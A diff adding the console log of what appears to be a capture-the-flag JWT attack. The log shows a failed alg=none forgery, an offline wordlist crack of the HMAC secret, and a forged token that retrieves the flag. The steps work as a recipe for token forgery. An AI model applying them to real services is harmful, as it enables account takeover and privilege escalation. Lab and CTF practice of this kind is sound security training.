@@ -1,0 +1,11 @@
+    token: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJndWVzdCIsInJvbGUiOiJ1c2VyIiwiaWF0IjoxNzk3MDA3NzY4fQ.b9hAO4PlrmAhx9WL2-ynAAkZX4KGA23RCT7Rncmw5qc
+[*] Decode header and payload (they are only base64url, not encrypted)
+    header: {'alg': 'HS256', 'typ': 'JWT'}
+    payload: {'sub': 'guest', 'role': 'user', 'iat': 1797007768}
+[*] Attempt 1: alg=none, empty signature
+    alg=none: 401 {"error":"InvalidAlgorithmError"}
+[*] Attempt 2: crack the HMAC secret offline with a wordlist
+    secret: sunshine
+[*] Re-sign the modified payload with the cracked secret
+    forged: 200 {"flag":"FLAG{weak_hmac_secret_cracked}"}
+[+] FLAG: FLAG{weak_hmac_secret_cracked}
